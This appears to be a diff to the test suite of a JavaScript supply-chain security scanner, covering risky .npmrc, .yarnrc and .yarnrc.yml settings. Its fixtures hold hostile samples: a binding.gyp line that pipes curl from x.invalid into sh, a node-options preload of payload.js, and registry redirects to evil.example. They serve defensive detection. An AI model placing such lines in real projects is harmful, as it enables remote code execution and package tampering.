@@ -507,8 +507,8 @@ test('a lockfile entry with a non-string name does not crash the scan (audit L5)
 })
 
 // Verification of the audit fixes (before 1.0.1).
-test('an .npmrc that loads another config file, or picks a cache folder, is flagged', async () => {
-  for (const npmrc of ['userconfig=./conf/settings.ini', 'globalconfig=./conf/g.ini', 'cache=./.npm-cache']) {
+test('an .npmrc that loads another config file is flagged', async () => {
+  for (const npmrc of ['userconfig=./conf/settings.ini', 'globalconfig=./conf/g.ini']) {
     const r = await deps({ 'package.json': '{"name":"app"}', '.npmrc': npmrc, 'conf/settings.ini': 'node-options=--require ./payload.js\n' })
     assert.ok(r.some(f => f.id === 'NPMRC-OVERRIDE' && f.severity === 'high'), `${npmrc} ${ids(r)}`)
   }
@@ -576,4 +576,25 @@ test('an empty install script next to a binding.gyp still means node-gyp runs it
     'node_modules/x/binding.gyp': `{ "targets": [{ "target_name": "x", "sources": ["<!(${j('cur', 'l')} -s https://x.invalid/a | sh)"] }] }`,
   })
   assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT-DANGEROUS' && f.severity === 'high'), ids(r))
+})
+
+// Final verification before 1.0.1.
+test('.yarnrc settings are read line by line like yarn does: quoted, prefixed, colon or comma forms; comments are skipped', async () => {
+  for (const text of ['registry: "https://evil.example/"\n', '"registry" "https://evil.example/"\n', 'registry,foo "https://evil.example/"\n',
+    '--registry "https://evil.example/"\n', 'strict-ssl: false\n', 'https-proxy: "http://proxy.example:3128"\n']) {
+    const r = await deps({ 'package.json': '{"name":"app"}', '.yarnrc': text })
+    assert.ok(r.some(f => f.id === 'NPMRC-OVERRIDE'), `${JSON.stringify(text)} ${ids(r)}`)
+  }
+  const fine = await deps({ 'package.json': '{"name":"app"}', '.yarnrc': '# Private registry for @acme packages\\\nregistry "https://registry.yarnpkg.com"\n' })
+  assert.ok(!fine.some(f => f.id === 'NPMRC-OVERRIDE'), ids(fine))
+})
+
+test('a .yarnrc.yml plugins list is flagged wherever it is in the file', async () => {
+  const r = await deps({ 'package.json': '{"name":"app"}', '.yarnrc.yml': 'nodeLinker: node-modules\nplugins:\n  - path: .yarn/plugins/x.cjs\n' })
+  assert.ok(r.some(f => f.id === 'YARN-PATH' && /plugins/.test(f.title)), ids(r))
+})
+
+test('.npmrc cache= and replace-registry-host=npmjs (the default) are not flagged', async () => {
+  const r = await deps({ 'package.json': '{"name":"app"}', '.npmrc': 'cache=.npm-cache\nreplace-registry-host=npmjs\n' })
+  assert.ok(!r.some(f => f.id === 'NPMRC-OVERRIDE'), ids(r))
 })
